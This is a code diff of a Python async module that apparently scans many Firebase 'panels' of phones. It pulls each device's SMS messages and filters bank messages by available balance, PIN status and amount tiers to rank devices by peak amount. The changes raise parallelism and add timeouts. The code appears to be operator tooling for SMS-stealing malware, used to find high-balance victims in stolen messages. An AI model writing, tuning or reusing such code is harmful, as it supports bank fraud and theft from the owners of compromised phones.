@@ -23,8 +23,9 @@ from firebase_client import FirebaseDevices, online_status
 
 IST = ZoneInfo("Asia/Kolkata")
 
-PANEL_PARALLEL = int(os.getenv("SEARCH_PANEL_PARALLEL", "60"))
-DEVICE_BATCH = int(os.getenv("SEARCH_DEVICE_BATCH", "12"))
+PANEL_PARALLEL = int(os.getenv("SEARCH_PANEL_PARALLEL", "100"))
+DEVICE_BATCH = int(os.getenv("SEARCH_DEVICE_BATCH", "18"))
+SEARCH_PANEL_TIMEOUT = float(os.getenv("SEARCH_PANEL_TIMEOUT_SEC", "20"))
 SMS_LIMIT = {1: 550, 3: 900, 7: 1200, 15: 1600, 30: 2000, 0: 2500}
 CLIENT_PATHS = tuple(
     p.strip()
@@ -152,7 +153,7 @@ def _parse_device_row(
 
 
 async def _firebase_get(
-    client: httpx.AsyncClient, base: str, auth: str | None, path: str, timeout: float = 8.0
+    client: httpx.AsyncClient, base: str, auth: str | None, path: str, timeout: float = 6.0
 ) -> Any:
     base = base.rstrip("/")
     auths: list[str | None] = []
@@ -208,7 +209,7 @@ async def _get_messages_url(
     client: httpx.AsyncClient, url: str
 ) -> dict[str, Any] | None:
     try:
-        r = await client.get(url, timeout=7.0)
+        r = await client.get(url, timeout=5.0)
     except httpx.HTTPError:
         return None
     if r.status_code >= 400:
@@ -344,42 +345,57 @@ async def run_bank_search(
     t0 = time.monotonic()
 
     async def one_panel(panel_url: str, auth: str | None) -> None:
-        async with sem:
-            devices = await fetch_panel_devices(client, panel_url, auth, threshold)
-        if devices:
-            panels_hit.add(panel_url.lower())
-        batch = [
-            d
-            for d in devices
-            if _passes_status(d["status"], opts) and _passes_pin(d["hasPin"], opts)
-        ]
+        async def work() -> None:
+            async with sem:
+                devices = await fetch_panel_devices(client, panel_url, auth, threshold)
+            if devices:
+                panels_hit.add(panel_url.lower())
+            batch = [
+                d
+                for d in devices
+                if _passes_status(d["status"], opts) and _passes_pin(d["hasPin"], opts)
+            ]
 
-        async def scan_dev(d: dict[str, Any]) -> None:
-            data = await fetch_device_messages(client, d, limit)
-            r = process_bank_messages(data, opts.days)
-            if not r["bankSmsCount"]:
-                return
-            if opts.avl_bal and not r["maxBalance"]:
-                if not any("avl bal" in (x["text"] or "").lower() for x in r["bankSms"]):
+            async def scan_dev(d: dict[str, Any]) -> None:
+                try:
+                    data = await asyncio.wait_for(
+                        fetch_device_messages(client, d, limit), timeout=12.0
+                    )
+                except asyncio.TimeoutError:
                     return
-            row = {**d, **r, "peakAmount": 0}
-            row["peakAmount"] = device_peak_amount(row)
-            if not _passes_tier(row, tier):
-                return
-            results.append(row)
+                r = process_bank_messages(data, opts.days)
+                if not r["bankSmsCount"]:
+                    return
+                if opts.avl_bal and not r["maxBalance"]:
+                    if not any("avl bal" in (x["text"] or "").lower() for x in r["bankSms"]):
+                        return
+                row = {**d, **r, "peakAmount": 0}
+                row["peakAmount"] = device_peak_amount(row)
+                if not _passes_tier(row, tier):
+                    return
+                results.append(row)
 
-        for i in range(0, len(batch), DEVICE_BATCH):
-            await asyncio.gather(*[scan_dev(d) for d in batch[i : i + DEVICE_BATCH]])
-            prog.devices_scanned += len(batch[i : i + DEVICE_BATCH])
+            for i in range(0, len(batch), DEVICE_BATCH):
+                await asyncio.gather(
+                    *[scan_dev(d) for d in batch[i : i + DEVICE_BATCH]],
+                    return_exceptions=True,
+                )
+                prog.devices_scanned += len(batch[i : i + DEVICE_BATCH])
 
+        try:
+            await asyncio.wait_for(work(), timeout=SEARCH_PANEL_TIMEOUT)
+        except asyncio.TimeoutError:
+            pass
         prog.panels_done += 1
         prog.matched = len(results)
         if on_progress and (
-            prog.panels_done % 40 == 0 or prog.panels_done == prog.panels_total
+            prog.panels_done % 25 == 0 or prog.panels_done == prog.panels_total
         ):
             await on_progress(prog)
 
-    await asyncio.gather(*[one_panel(url, auth) for url, auth in panels])
+    await asyncio.gather(
+        *[one_panel(url, auth) for url, auth in panels], return_exceptions=True
+    )
 
     filtered = [r for r in results if r.get("bankSms")]
     if not filtered and opts.avl_bal and tier.get("min", 0) >= 2000:
